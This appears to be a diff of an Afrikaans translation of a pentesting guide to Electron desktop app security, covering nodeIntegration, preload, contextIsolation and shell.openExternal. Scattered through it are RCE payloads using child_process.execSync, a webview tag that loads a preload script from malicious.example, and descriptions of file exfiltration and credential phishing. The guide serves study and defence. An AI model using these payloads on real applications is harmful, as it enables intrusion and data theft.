@@ -1,19 +1,19 @@
-# Electron Desktop Apps
+# <span class="translation-source-anchor" id="electron-desktop-apps"></span>Electron-lessenaartoepassings
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Inleiding
+## <span class="translation-source-anchor" id="introduction"></span>Inleiding
 
-Electron kombineer ’n bevoorregte **Node.js**-hoofproses met **Chromium**-weergaweprosesse. Electron is nie ’n webblaaier nie: toepassingskode kan doelbewus vermoëns soos toegang tot die lêerstelsel en shell blootstel, dus vereis die laai van onbetroubare inhoud strenger grensontwerp as ’n gewone webwerf.<sup>[[21]](#references)</sup>
+Electron kombineer ’n bevoorregte **Node.js**-hoofproses met **Chromium**-renderprosesse. Electron is nie ’n webblaaier nie: toepassingskode kan doelbewus vermoëns soos toegang tot die lêerstelsel en die opdragdop beskikbaar stel, dus vereis die laai van onvertroude inhoud ’n strenger ontwerp van die veiligheidsgrens as ’n gewone webwerf.<sup>[[21]](#references)</sup>
 
-Electron-toepassingskode word gewoonlik in ’n `.asar`-argief verpak. Pak dit uit voordat jy die bronkode hersien:
+Electron-toepassingskode word gewoonlik in ’n `.asar`-argief verpak. Pak dit uit voordat jy die bronkode nagaan:
 
 ```bash
 npx asar extract app.asar destfolder #Extract everything
 npx asar extract-file app.asar main.js #Extract just a file
 ```
 
-Die toepassing se `package.json` identifiseer sy hoofintreepunt. Daardie lêer skep gewoonlik renderer-vensters en stel hul sekuriteitsensitiewe `webPreferences` in.
+Die toepassing se `package.json` identifiseer die hooftoegangspunt daarvan. Dié lêer skep gewoonlik renderer-vensters en stel hul sekuriteitsensitiewe `webPreferences` op.
 
 ```json
 {
@@ -21,14 +21,14 @@ Die toepassing se `package.json` identifiseer sy hoofintreepunt. Daardie lêer s
   "main": "./app/index.js",
 ```
 
-Electron het twee hoofprosestipes:
+Electron het twee hooftipes prosesse:
 
-- Main Process (het volledige toegang tot NodeJS)
-- Renderer Process (behoort om sekuriteitsredes beperkte toegang tot NodeJS te hê)
+- Hoofproses (het volle toegang tot NodeJS)
+- Renderproses (behoort om veiligheidsredes beperkte toegang tot NodeJS te hê)
 
-![Electron Desktop Apps - Inleiding: Renderer Process (behoort om sekuriteitsredes beperkte toegang tot NodeJS te hê)](<../../images/image (182).png>)
+![Electron-rekenaartoepassings - Inleiding: Renderproses (behoort om veiligheidsredes beperkte toegang tot NodeJS te hê)](<../../images/image (182).png>)
 
-'n **renderer process** sal 'n blaaiervenster wees wat 'n lêer laai:<sup>[[3]](#references)</sup>
+’n **renderproses** is ’n blaaiervenster wat ’n lêer laai:<sup>[[3]](#references)</sup>
 
 ```javascript
 const { BrowserWindow } = require("electron")
@@ -38,20 +38,20 @@ let win = new BrowserWindow()
 win.loadURL(`file://path/to/index.html`)
 ```
 
-Die **main process** konfigureer elke renderer process, gewoonlik wanneer ’n `BrowserWindow` geskep word. Veilige instellings verminder die kans dat ’n gekompromitteerde renderer process tot native code execution kan lei, maar maak nie onbetroubare inhoud inherent veilig nie.<sup>[[21]](#references)[[22]](#references)</sup>
+Die **hoofproses** stel elke renderer-proses op, gewoonlik wanneer ’n `BrowserWindow` geskep word. Veilige instellings verminder die kans dat ’n gekompromitteerde renderer tot die uitvoering van inheemse kode kan lei, maar dit maak onvertroude inhoud nie vanself veilig nie.<sup>[[21]](#references)[[22]](#references)</sup>
 
 Gaan ten minste hierdie renderer-voorkeure na:<sup>[[22]](#references)</sup>
 
-- **`nodeIntegration`** is by verstek `false`. As dit geaktiveer word, kry renderer-JavaScript toegang tot Node.js-API’s en word daardie renderer se sandbox ook gedeaktiveer.
-- **`contextIsolation`** is by verstek `true`. Dit skei die bladsy se JavaScript-konteks van die konteks wat deur preload-skripte en Electron-internals gebruik word.
-- **`preload`** het geen verstekpad nie. ’n Gekonfigureerde preload-skrip loop voordat bladsyskripte loop en kan streng afgebakende API’s via `contextBridge` blootstel.
+- **`nodeIntegration`** is by verstek `false`. As dit geaktiveer word, kry renderer-JavaScript toegang tot Node.js-API’s, en die sandbox van daardie renderer word ook gedeaktiveer.
+- **`contextIsolation`** is by verstek `true`. Dit skei die bladsy se JavaScript-konteks van die konteks wat deur preload-skripte en Electron se interne komponente gebruik word.
+- **`preload`** het geen verstekpad nie. ’n Gekonfigureerde preload-skrip loop voor die bladsy se skripte en kan API’s met ’n nou omskrewe reikwydte deur `contextBridge` beskikbaar stel.
 - **`sandbox`** is sedert Electron 20 by verstek `true`. Dit beperk die renderer se toegang tot bedryfstelselhulpbronne; as `nodeIntegration: true` gestel word, word dit gedeaktiveer.
 - **`nodeIntegrationInWorker`** is by verstek `false` en beheer Node.js-integrasie in Web Workers.
 - **`nodeIntegrationInSubFrames`** is by verstek `false`.
-  - As **`nodeIntegration`** **geaktiveer** is, laat dit die gebruik van **Node.js-API’s** toe in webblaaie wat **in iframes gelaai** word binne ’n Electron-toepassing.
-  - As **`nodeIntegration`** **gedeaktiveer** is, laai preloads in die iframe
+  - As **`nodeIntegration`** **geaktiveer** is, laat dit die gebruik van **Node.js-API’s** toe op webblaaie wat **in iframes gelaai word** binne ’n Electron-toepassing.
+  - As **`nodeIntegration`** **gedeaktiveer** is, sal preloads in die iframe laai
 
-Voorbeeld van konfigurasie:
+Voorbeeld van ’n konfigurasie:
 
 ```javascript
 const mainWindowOptions = {
@@ -79,7 +79,7 @@ const mainWindowOptions = {
 }
 ```
 
-Sommige **RCE payloads** van [hier](https://7as.es/electron/nodeIntegration_rce.txt):<sup>[[7]](#references)</sup>
+Enkele **RCE-payloads** van [hier](https://7as.es/electron/nodeIntegration_rce.txt):<sup>[[7]](#references)</sup>
 
 ```html
 Example Payloads (Windows):
@@ -105,23 +105,27 @@ Example Payloads (Linux & MacOS):
   onerror="alert(require('child_process').execSync('uname -a').toString());" />
 ```
 
-### Vang verkeer op
+### <span class="translation-source-anchor" id="popup-handling-in-embedded-previews"></span>Hantering van opspringvensters in ingebedde voorskoue
 
-Wysig die start-main-konfigurasie en voeg die gebruik van ’n proxy by, soos:
+Wanneer ’n Electron-toepassing skripbare HTML inbed en `window.open` slegs in die voorskou wysig, kan ’n pas geskepte kinderraam steeds ’n ongewysigde opspringvenster-API beskikbaar stel. In die aangemelde ChatGPT Classic-kliënt het daardie oproep ’n opspringvenster sonder ’n gebruikerhandeling oopgemaak. Dit was kliëntspesifiek, en die voorskou is later reggestel. Sien die [tegniek vir opspringvensters in kinderraamwerke](../../pentesting-web/xss-cross-site-scripting/iframes-in-xss-and-csp.md#child-frame-popup-api-bypasses-a-patched-wrapper) vir die sandbox-voorvereistes en voorbeeld.<sup>[[26]](#references)</sup>
+
+### <span class="translation-source-anchor" id="capture-traffic"></span>Vang verkeer vas
+
+Wysig die start-main-konfigurasie en voeg die gebruik van ’n instaanbediener by, soos:
 
 ```javascript
 "start-main": "electron ./dist/main/main.js --proxy-server=127.0.0.1:8080 --ignore-certificateerrors",
 ```
 
-## Statiese nasporing van ASAR-na-native-grense met REA
+## <span class="translation-source-anchor" id="static-asar-to-native-boundary-tracing-with-rea"></span>Statiese nasporing van die ASAR-na-native-grens met REA
 
-**REA** kan ’n ASAR- of onttrekte toepassingsgids lees sonder om sy JavaScript-bootstrap uit te voer. Die toepassingsgrafiek teken pakketinskappunte, gebondelde modules, `BrowserWindow`- en preload-instellings, `contextBridge`-lede, IPC-registrasies, versoeke om native-byvoegings en source-map-identiteite aan. Dit bied ’n beginpunt om ’n renderer-blootgestelde vermoë na ’n bevoorregte hoofproses-hanteerder na te spoor.<sup>[[23]](#references)[[24]](#references)</sup>
+**REA** kan ’n ASAR of ’n uitgepakte toepassingsgids lees sonder om die JavaScript-bootstrap daarvan uit te voer. Sy toepassingsgrafiek teken pakket-toegangspunte, saamgebondelde modules, `BrowserWindow` en preload-instellings, `contextBridge`-lede, IPC-registrasies, versoeke vir native-byvoegings en source-map-identiteite aan. Dit bied ’n beginpunt om ’n vermoë wat aan ’n renderer blootgestel is, na ’n bevoorregte hanteerder in die hoofproses na te spoor.<sup>[[23]](#references)[[24]](#references)</sup>
 
 ```bash
 rea analyze-javascript-application /absolute/path/to/app.asar --json > application-evidence.json
 ```
 
-Vir ’n letterlike kenmerkstring, stuur die volledige Evidence-rekord as `application` deur en vervang die seed met een wat in die teiken waargeneem is:<sup>[[25]](#references)</sup>
+Vir ’n letterlike kenmerkstring, gee die volledige Evidence-rekord deur as `application` en vervang die saadwaarde met een wat in die teiken waargeneem is:<sup>[[25]](#references)</sup>
 
 ```bash
 node --input-type=module -e '
@@ -133,23 +137,23 @@ writeFileSync("trace-input.json", JSON.stringify({
 rea trace-application-feature ./trace-input.json --json
 ```
 
-Dieselfde `trace_application_feature`-werkvloei aanvaar ook ’n waargenome letterlike API-lid, IPC-kanaal of module as saad. Gaan die resulterende hanteerderpad, valideringskandidate en inheemse oorhandiging na aan die hand van die teruggekeerde bronliggings. ’n Renderer-`invoke` pas slegs by een unieke `ipcMain.handle`/`handleOnce`-kandidaat op presies dieselfde letterlike kanaal; `send` vereis eweneens een unieke `ipcMain.on`/`once`/`addListener`-kandidaat. Dinamiese of duplikaat-hanteerders bly onopgelos. ’n Versoekte `.node`-lid is nie ’n geverifieerde inheemse uitvoer nie; ooreenstemmende Hopper/Ghidra-bewyse moet dieselfde artefakdigest hê voordat dié gevolgtrekking gemaak word. Statiese bereikbaarheid bewys ook nie dat die pad uitgevoer is nie.<sup>[[24]](#references)[[25]](#references)</sup>
+Dieselfde `trace_application_feature`-werkvloei aanvaar ook ’n waargenome letterlike API-lid, IPC-kanaal of module as beginpunt. Kontroleer die voortspruitende handler-pad, valideringskandidate en oordrag na inheemse kode teen die bronliggings wat teruggestuur is. ’n Renderer se `invoke` kan slegs gekoppel word aan een unieke `ipcMain.handle`/`handleOnce`-kandidaat op presies dieselfde letterlike kanaal; `send` vereis eweneens een unieke `ipcMain.on`/`once`/`addListener`-kandidaat. Dinamiese of gedupliseerde handlers bly onopgelos. ’n Aangevraagde `.node`-lid is nie ’n geverifieerde inheemse uitvoer nie; ooreenstemmende Hopper/Ghidra-bewyse moet dieselfde artefak-digest hê voordat daardie gevolgtrekking gemaak kan word. Statiese bereikbaarheid bewys ook nie dat die pad uitgevoer is nie.<sup>[[24]](#references)[[25]](#references)</sup>
 
-Vir die vertrouensgrens tussen renderer en main en hanteerdervalidering, sien [Electron contextIsolation RCE via IPC](electron-contextisolation-rce-via-ipc.md).
+Vir die vertrouensgrens tussen die renderer en die hoofproses, asook handler-validering, sien [Electron contextIsolation RCE via IPC](electron-contextisolation-rce-via-ipc.md).
 
-Vir inheemse opvolgwerk wat aan ’n verskaffer gebind is, sien [Reversing Tools & Basic Methods](../../reversing/reversing-tools-basic-methods/#evidence-backed-native-investigation-with-rea).
+Vir opvolgwerk oor inheemse kode aan die verskafferkant, sien [Omgekeerde-ingenieurswerktuie en basiese metodes](../../reversing/reversing-tools-basic-methods/#evidence-backed-native-investigation-with-rea).
 
-## Electron se aanvaloppervlak vir outomatiese opdaterings
+## <span class="translation-source-anchor" id="electron-auto-update-attack-surface"></span>Aanvalsoppervlak vir Electron se outomatiese opdatering
 
-Vir integriteit van vrystellingsvoere, terugrol, verwarring oor ondertekende kanale en TOCTOU met stellêers, sien [Electron auto-update trust boundaries](electron-auto-update-trust-boundaries.md).
+Vir die integriteit van die vrystellingsvoer, terugrol, verwarring oor ondertekende kanale en TOCTOU met voorbereidingslêers, sien [Vertrouensgrense vir Electron se outomatiese opdatering](electron-auto-update-trust-boundaries.md).
 
-## Electron Local Code Injection
+## <span class="translation-source-anchor" id="electron-local-code-injection"></span>Plaaslike kode-inspuiting in Electron
 
-Met plaaslike skryf- of instrumentasietoegang tot ’n geïnstalleerde toepassing, sien [Electron local code injection and snapshot tampering](electron-local-code-injection-and-snapshot-tampering.md) vir ASAR-/main-process- en V8-snapshotpaaie, asook die OS-spesifieke skakels.
+As jy plaaslike skryftoegang of instrumentasietoegang tot ’n geïnstalleerde app het, sien [Plaaslike kode-inspuiting in Electron en peuter met snapshots](electron-local-code-injection-and-snapshot-tampering.md) vir ASAR-/hoofproses- en V8-snapshot-paaie, asook die bedryfstelselspesifieke skakels.
 
 ## RCE: XSS + nodeIntegration
 
-As **nodeIntegration** op **on** gestel is, kan ’n webblad se JavaScript maklik Node.js-funksies gebruik deur bloot `require()` aan te roep. Byvoorbeeld, die manier om die calc-toepassing op Windows uit te voer, is:
+As **nodeIntegration** op **on** gestel is, kan ’n webblad se JavaScript Node.js-funksies maklik gebruik deur bloot die `require()` aan te roep. Byvoorbeeld, só word die sakrekenaartoepassing op Windows uitgevoer:
 
 ```html
 <script>
@@ -163,7 +167,7 @@ As **nodeIntegration** op **on** gestel is, kan ’n webblad se JavaScript makli
 
 ## RCE: preload
 
-Die script wat in hierdie instelling aangedui word, word **voor ander scripts in die renderer gelaai**, dus het dit **onbeperkte toegang tot Node-API's**:
+Die skrip wat in hierdie instelling aangedui word, word v**oor ander skripte in die weergewer gelaai** en het dus **onbeperkte toegang tot Node-API's**:
 
 ```javascript
 new BrowserWindow{
@@ -174,7 +178,7 @@ new BrowserWindow{
 });
 ```
 
-Daarom kan die script node-features na bladsye uitvoer:
+Daarom kan die skrip node-features na bladsye uitvoer:
 
 ```javascript:preload.js
 typeof require === "function"
@@ -192,17 +196,17 @@ window.runCalc = function () {
 </body>
 ```
 
-> [!NOTE] > **As `contextIsolation` aan is, sal dit nie werk nie**
+> [!NOTE] > **As `contextIsolation` aangeskakel is, sal dit nie werk nie**
 
 ## RCE: XSS + contextIsolation
 
-_**contextIsolation**_ skep **geskeide kontekste tussen die webblad se skrifte en Electron se interne JavaScript-kode**, sodat die JavaScript-uitvoering van elke stuk kode nie die ander beïnvloed nie. Dit is ’n noodsaaklike kenmerk om die moontlikheid van RCE uit te skakel.
+Die _**contextIsolation**_ skep **afsonderlike kontekste vir die webblad se skripte en Electron se interne JavaScript-kode**, sodat die uitvoering van JavaScript in die een konteks nie die ander beïnvloed nie. Dit is ’n noodsaaklike funksie om die moontlikheid van RCE uit te skakel.
 
 As die kontekste nie geïsoleer is nie, kan ’n aanvaller:
 
 1. **Willekeurige JavaScript in die renderer uitvoer** (XSS of navigasie na eksterne webwerwe)
-2. **Die ingeboude metode oorskryf** wat in preload- of Electron-interne kode gebruik word, met ’n eie funksie
-3. Die gebruik van die **oorskryfde funksie aktiveer**
+2. **Die ingeboude metode oorskryf** wat in preload- of Electron se interne kode gebruik word, met ’n eie funksie
+3. Die gebruik van die **oorskryfde funksie** **aktiveer**
 4. RCE?
 
 Daar is 2 plekke waar ingeboude metodes oorskryf kan word: in preload-kode of in Electron se interne kode:
@@ -222,40 +226,40 @@ electron-contextisolation-rce-via-electron-internal-code.md
 electron-contextisolation-rce-via-ipc.md
 {{#endref}}
 
-### Omseiling van klikgebeurtenis
+### <span class="translation-source-anchor" id="bypass-click-event"></span>Omseil die klikgebeurtenis
 
-As daar beperkings toegepas word wanneer jy op ’n skakel klik, kan jy dit dalk omseil deur eerder ’n middelklik as ’n gewone linksklik te doen.
+As beperkings geld wanneer jy op ’n skakel klik, kan jy dit moontlik omseil deur **met die middelste muisknoppie te klik** in plaas van met die gewone linkermuisknoppie.
 
 ```javascript
 window.addEventListener('click', (e) => {
 ```
 
-## RCE via shell.openExternal
+## <span class="translation-source-anchor" id="rce-via-shellopenexternal"></span>RCE deur shell.openExternal
 
-Vir meer inligting oor hierdie voorbeelde, kyk na [https://shabarkin.medium.com/1-click-rce-in-electron-applications-79b52e1fe8b8](https://shabarkin.medium.com/1-click-rce-in-electron-applications-79b52e1fe8b8) en [https://benjamin-altpeter.de/shell-openexternal-dangers/](https://benjamin-altpeter.de/shell-openexternal-dangers/)<sup>[[8]](#references)[[9]](#references)</sup>
+Vir meer inligting oor hierdie voorbeelde, raadpleeg [https://shabarkin.medium.com/1-click-rce-in-electron-applications-79b52e1fe8b8](https://shabarkin.medium.com/1-click-rce-in-electron-applications-79b52e1fe8b8) en [https://benjamin-altpeter.de/shell-openexternal-dangers/](https://benjamin-altpeter.de/shell-openexternal-dangers/)<sup>[[8]](#references)[[9]](#references)</sup>
 
-Wanneer ’n Electron-desktoptoepassing ontplooi word, is dit noodsaaklik om seker te maak dat die instellings vir `nodeIntegration` en `contextIsolation` korrek is. Daar is vasgestel dat hierdie instellings effektief kliëntkant-uitvoering van afgeleë kode (RCE) teen preload-skripte of Electron se native kode vanuit die hoofproses voorkom.
+Wanneer ’n Electron-rekenaartoepassing ontplooi word, is dit noodsaaklik om die korrekte instellings vir `nodeIntegration` en `contextIsolation` te verseker. Dit is vasgestel dat **kliëntkant-afgeleë kode-uitvoering (RCE)** wat op vooraflaaiskripte of Electron se inheemse kode vanuit die hoofproses gemik is, doeltreffend deur hierdie instellings voorkom word.
 
-Wanneer ’n gebruiker met skakels interaksie het of nuwe vensters oopmaak, word spesifieke gebeurtenisluisteraars geaktiveer. Hierdie luisteraars is noodsaaklik vir die toepassing se sekuriteit en funksionaliteit:
+Wanneer ’n gebruiker met skakels omgaan of nuwe vensters oopmaak, word spesifieke gebeurtenisluisteraars geaktiveer wat noodsaaklik is vir die toepassing se sekuriteit en funksionaliteit:
 
 ```javascript
 webContents.on("new-window", function (event, url, disposition, options) {}
 webContents.on("will-navigate", function (event, url) {}
 ```
 
-Hierdie listeners word **deur die desktop application oorskryf** om sy eie **besigheidslogika** te implementeer. Die toepassing bepaal of ’n skakel waarop navigeer is intern of in ’n eksterne webblaaier oopgemaak moet word. Hierdie besluit word gewoonlik deur ’n funksie, `openInternally`, geneem. As hierdie funksie `false` teruggee, dui dit aan dat die skakel ekstern oopgemaak moet word deur die `shell.openExternal`-funksie te gebruik.
+Hierdie listeners word **deur die rekenaartoepassing oorskryf** om sy eie **besigheidslogika** te implementeer. Die toepassing evalueer of ’n skakel waarna genavigeer word, intern of in ’n eksterne webblaaier oopgemaak moet word. Hierdie besluit word gewoonlik deur ’n funksie geneem, `openInternally`. As hierdie funksie `false` teruggee, dui dit aan dat die skakel ekstern oopgemaak moet word deur die `shell.openExternal`-funksie te gebruik.
 
-**Hier is vereenvoudigde pseudokode:**
+**Hier is ’n vereenvoudigde pseudokode:**
 
 ![https://miro.medium.com/max/1400/1*iqX26DMEr9RF7nMC1ANMAA.png](<../../images/image (261).png>)
 
 ![https://miro.medium.com/max/1400/1*ZfgVwT3X1V_UfjcKaAccag.png](<../../images/image (963).png>)
 
-Electron JS-sekuriteit se beste praktyke raai af om onbetroubare inhoud met die `openExternal`-funksie te aanvaar, aangesien dit via verskeie protokolle tot RCE kan lei. Bedryfstelsels ondersteun verskillende protokolle wat RCE kan veroorsaak. Vir gedetailleerde voorbeelde en verdere verduideliking oor hierdie onderwerp, kan jy [hierdie bron](https://positive.security/blog/url-open-rce#windows-10-19042) raadpleeg, wat Windows-protokolvoorbeelde insluit waarmee hierdie kwesbaarheid uitgebuit kan word.<sup>[[10]](#references)</sup>
+Beste praktyke vir Electron JS-sekuriteit raai af om onvertroude inhoud met die `openExternal`-funksie te aanvaar, aangesien dit deur verskeie protokolle tot RCE kan lei. Bedryfstelsels ondersteun verskillende protokolle wat RCE kan veroorsaak. Vir gedetailleerde voorbeelde en verdere verduideliking oor hierdie onderwerp, kan jy [hierdie hulpbron](https://positive.security/blog/url-open-rce#windows-10-19042) raadpleeg; dit bevat voorbeelde van Windows-protokolle waarmee hierdie kwesbaarheid uitgebuit kan word.<sup>[[10]](#references)</sup>
 
-In macOS kan die `openExternal`-funksie uitgebuit word om arbitrêre opdragte uit te voer, soos in `shell.openExternal('file:///System/Applications/Calculator.app')`.
+In macos kan die `openExternal`-funksie uitgebuit word om arbitrêre opdragte uit te voer, soos in `shell.openExternal('file:///System/Applications/Calculator.app')`.
 
-**Voorbeelde van Windows-protokoluitbuitings sluit in:**
+**Voorbeelde van uitbuiting deur Windows-protokolle sluit die volgende in:**
 
 ```html
 <script>
@@ -277,19 +281,19 @@ In macOS kan die `openExternal`-funksie uitgebuit word om arbitrêre opdragte ui
 </script>
 ```
 
-## RCE: webviewTag + kwesbare preload IPC + shell.openExternal
+## <span class="translation-source-anchor" id="rce-webviewtag--vulnerable-preload-ipc--shellopenexternal"></span>RCE: webviewTag + kwesbare preload IPC + shell.openExternal
 
-Hierdie kwesbaarheid kan in **[hierdie verslag](https://flatt.tech/research/posts/escaping-electron-isolation-with-obsolete-feature/)** gevind word.<sup>[[11]](#references)</sup>
+Hierdie kwesbaarheid word in **[hierdie verslag](https://flatt.tech/research/posts/escaping-electron-isolation-with-obsolete-feature/)** beskryf.<sup>[[11]](#references)</sup>
 
-Die **webviewTag** is ’n **verouderde kenmerk** wat die gebruik van **NodeJS** in die **renderer process** toelaat. Dit behoort gedeaktiveer te word, aangesien dit toelaat dat ’n script binne die preload-konteks gelaai word, soos:
+Die **webviewTag** is ’n **verouderde funksie** wat die gebruik van **NodeJS** in die **renderer-proses** moontlik maak. Dit behoort gedeaktiveer te word, aangesien dit toelaat dat ’n skrip binne die preload-konteks gelaai word, soos volg:
 
 ```xml
 <webview src="https://example.com/" preload="file://malicious.example/test.js"></webview>
 ```
 
-Gevolglik kon ’n aanvaller wat daarin slaag om ’n arbitrêre bladsy te laai, daardie tag gebruik om **’n arbitrêre preload script te laai**.
+Daarom kan ’n aanvaller wat daarin slaag om ’n willekeurige bladsy te laai, daardie merker gebruik om **’n willekeurige vooraflaaiskrip te laai**.
 
-Hierdie preload script is toe misbruik om ’n **kwesbare IPC-diens (`skype-new-window`)** aan te roep, wat **`shell.openExternal`** aangeroep het om RCE te verkry:
+Hierdie vooraflaaiskrip is toe misbruik om ’n **kwesbare IPC-diens (`skype-new-window`)** aan te roep, wat **`shell.openExternal`** aangeroep het om RCE te verkry:
 
 ```javascript
 (async() => {
@@ -302,13 +306,13 @@ Hierdie preload script is toe misbruik om ’n **kwesbare IPC-diens (`skype-new-
 })();
 ```
 
-## Lees van interne lêers: XSS + contextIsolation
+## <span class="translation-source-anchor" id="reading-internal-files-xss--contextisolation"></span>Interne lêers lees: XSS + contextIsolation
 
-**Deur `contextIsolation` te deaktiveer, kan `<webview>`-tags**, soortgelyk aan `<iframe>`, gebruik word om plaaslike lêers te lees en te eksfiltreer. ’n Voorbeeld wys hoe om hierdie kwesbaarheid uit te buit om die inhoud van interne lêers te lees:<sup>[[2]](#references)</sup>
+**Die deaktivering van `contextIsolation` maak die gebruik van `<webview>`-etikette moontlik**, soortgelyk aan `<iframe>`, om plaaslike lêers te lees en uit te smokkel. ’n Voorbeeld wys hoe hierdie kwesbaarheid uitgebuit kan word om die inhoud van interne lêers te lees:<sup>[[2]](#references)</sup>
 
-![RCE: webviewTag + vulnerable preload IPC + shell.openExternal - Lees van interne lêers: XSS + contextIsolation: Deur contextIsolation te deaktiveer, kan tags gebruik word, soortgelyk aan , om...](<../../images/1 u1jdRYuWAEVwJmf_F2ttJg (1).png>)
+![RCE: webviewTag + kwesbare preload IPC + shell.openExternal - Interne lêers lees: XSS + contextIsolation: Die deaktivering van contextIsolation maak die gebruik van etikette moontlik, soortgelyk aan , om...](<../../images/1 u1jdRYuWAEVwJmf_F2ttJg (1).png>)
 
-Verder word ’n ander metode gedeel om **’n interne lêer te lees**, wat ’n kritieke kwesbaarheid vir die lees van plaaslike lêers in ’n Electron-desktoptoepassing beklemtoon. Dit behels dat ’n script ingevoeg word om die toepassing uit te buit en data te eksfiltreer:
+Verder word ’n ander metode om **’n interne lêer te lees** beskryf, wat ’n kritieke kwesbaarheid vir die lees van plaaslike lêers in ’n Electron-rekenaartoepassing uitlig. Dit behels die inspuiting van ’n skrip om die toepassing uit te buit en data uit te smokkel:
 
 ```html
 <br /><br /><br /><br />
@@ -326,25 +330,25 @@ Verder word ’n ander metode gedeel om **’n interne lêer te lees**, wat ’n
 </h1>
 ```
 
-## **RCE: XSS + Ou Chromium**
+## <span class="translation-source-anchor" id="rce-xss--old-chromium"></span>**RCE: XSS + Ou Chromium**
 
-As die **Chromium**-weergawe wat saam met die toepassing gebundel is oud is en bekende kwesbaarhede het, kan dit moontlik wees om dit uit te buit en XSS in RCE te omskep.<sup>[[20]](#references)</sup>\
-Jy kan ’n voorbeeld in hierdie **writeup** sien: [https://blog.electrovolt.io/posts/discord-rce/](https://blog.electrovolt.io/posts/discord-rce/)<sup>[[12]](#references)</sup>
+As die **Chromium**-weergawe wat saam met die toepassing gebundel is, oud is en bekende kwesbaarhede het, kan dit moontlik uitgebuit word om XSS in RCE te omskep.<sup>[[20]](#references)</sup>\
+Jy kan ’n voorbeeld in hierdie **beskrywing** sien: [https://blog.electrovolt.io/posts/discord-rce/](https://blog.electrovolt.io/posts/discord-rce/)<sup>[[12]](#references)</sup>
 
-## **XSS Phishing via interne URL-regex-bypass**
+## <span class="translation-source-anchor" id="xss-phishing-via-internal-url-regex-bypass"></span>**XSS-uitvissing deur die regex vir interne URL’s te omseil**
 
-As jy XSS vind, maar **nie RCE kan aktiveer of interne lêers kan steel nie**, kan jy steeds probeer om **geloofsbriewe via phishing te steel**.<sup>[[1]](#references)</sup>
+As jy XSS vind maar **nie RCE kan aktiveer of interne lêers kan steel nie**, kan jy steeds probeer om **aanmeldbewyse deur uitvissing te steel**.<sup>[[1]](#references)</sup>
 
-Inspekteer eers die front-end-kode om te bepaal wat gebeur wanneer ’n nuwe URL oopgemaak word:
+Ondersoek eers die frontend-kode om vas te stel wat gebeur wanneer ’n nuwe URL oopgemaak word:
 
 ```javascript
 webContents.on("new-window", function (event, url, disposition, options) {} // opens the custom openInternally function (it is declared below)
 webContents.on("will-navigate", function (event, url) {}                    // opens the custom openInternally function (it is declared below)
 ```
 
-Die oproep na **`openInternally`** bepaal of ’n platforms skakel in die **lessenaarvenster** oopmaak, of ’n derdepartyhulpbron in die stelselblaaier oopmaak.
+Die aanroep van **`openInternally`** bepaal of ’n platformskakel in die **lessenaarvenster** oopmaak of ’n derdepartyhulpbron in die stelselblaaier oopmaak.
 
-As die URL-allowlist-regex van die funksie omseil kan word—byvoorbeeld omdat punte in ’n gasheernaam nie ge-escape is nie—kan ’n aanvaller XSS misbruik om ’n oortuigende aanmeldboodskap op infrastruktuur onder die aanvaller se beheer oop te maak:
+As die funksie se regex vir die URL-toelaatlys omseil kan word—byvoorbeeld omdat punte in ’n gasheernaam nie ontsnap is nie—kan ’n aanvaller XSS misbruik om ’n oortuigende versoek om aanmeldbewyse op infrastruktuur onder die aanvaller se beheer oop te maak:
 
 ```html
 <script>
@@ -352,25 +356,25 @@ As die URL-allowlist-regex van die funksie omseil kan word—byvoorbeeld omdat p
 </script>
 ```
 
-## `file://`-protokol
+## <span class="translation-source-anchor" id="file-protocol"></span>`file://`-protokol
 
-Soos genoem in [die Electron-sekuriteitsgids](https://www.electronjs.org/docs/latest/tutorial/security#18-avoid-usage-of-the-file-protocol-and-prefer-usage-of-custom-protocols), kry bladsye wat op **`file://`** loop, breë lêertoegang. Gevolglik kan **XSS gebruik word om arbitrêre lêers** vanaf die gebruiker se masjien te laai. ’n Behoorlik ontwerpte **custom protocol** kan toegang tot ’n spesifieke stel lêers beperk.<sup>[[21]](#references)</sup>
+Soos vermeld in [die Electron-sekuriteitsgids](https://www.electronjs.org/docs/latest/tutorial/security#18-avoid-usage-of-the-file-protocol-and-prefer-usage-of-custom-protocols), kry bladsye wat op **`file://`** loop, wye toegang tot lêers. Gevolglik **kan XSS moontlik gebruik word om arbitrêre lêers** vanaf die gebruiker se rekenaar te laai. ’n Korrek ontwerpte **pasgemaakte protokol** kan toegang tot ’n spesifieke stel lêers beperk.<sup>[[21]](#references)</sup>
 
-Vir ’n afsonderlike omseiling van lêeromvang in die werkerkonteks van voorskoue in desktop-assistente, sien [AI assistant embedded browser trust boundaries](../../AI/AI-Embedded-Browser-Trust-Boundaries.md#worker-context-bypass-of-a-local-previews-file-scope).
+Vir ’n afsonderlike omseiling van lêeromvang in ’n worker-konteks by voorskoue in rekenaarassistentprogramme, sien [vertrouensgrense vir ingebedde blaaiers in AI-assistente](../../AI/AI-Embedded-Browser-Trust-Boundaries.md#worker-context-bypass-of-a-local-previews-file-scope).
 
 ## Remote-module
 
-Die Electron Remote-module stel **renderer-prosesse in staat om toegang tot main-proses-API’s te kry**, wat kommunikasie binne ’n Electron-toepassing vergemaklik. Die aktivering van hierdie module hou egter beduidende sekuriteitsrisiko’s in. Dit vergroot die toepassing se aanvalsvlak en maak dit meer vatbaar vir kwesbaarhede soos cross-site scripting (XSS)-aanvalle.
+Die Electron Remote-module laat **renderer-prosesse toe om toegang tot hoofproses-API’s te verkry**, wat kommunikasie binne ’n Electron-toepassing vergemaklik. Die aktivering van hierdie module hou egter beduidende sekuriteitsrisiko’s in. Dit vergroot die toepassing se aanvalsoppervlak en maak dit meer vatbaar vir kwesbaarhede soos cross-site scripting (XSS)-aanvalle.
 
 > [!TIP]
-> Hoewel die **remote**-module sommige API’s van main aan renderer-prosesse blootstel, is dit nie maklik om RCE te kry deur slegs die komponente te misbruik nie. Die komponente kan egter sensitiewe inligting blootstel.
+> Hoewel die **remote**-module sommige API’s van die hoofproses aan renderer-prosesse blootstel, is dit nie eenvoudig om RCE te verkry deur slegs die komponente te misbruik nie. Die komponente kan egter sensitiewe inligting blootstel.
 
 > [!WARNING]
-> Baie toepassings wat steeds die remote-module gebruik, doen dit op ’n manier wat vereis dat NodeIntegration in die renderer-proses geaktiveer is, wat ’n **groot sekuriteitsrisiko** is.
+> Baie toepassings wat steeds die remote-module gebruik, doen dit op ’n manier wat **vereis dat NodeIntegration geaktiveer moet wees** in die renderer-proses, wat ’n **geweldige sekuriteitsrisiko** is.
 
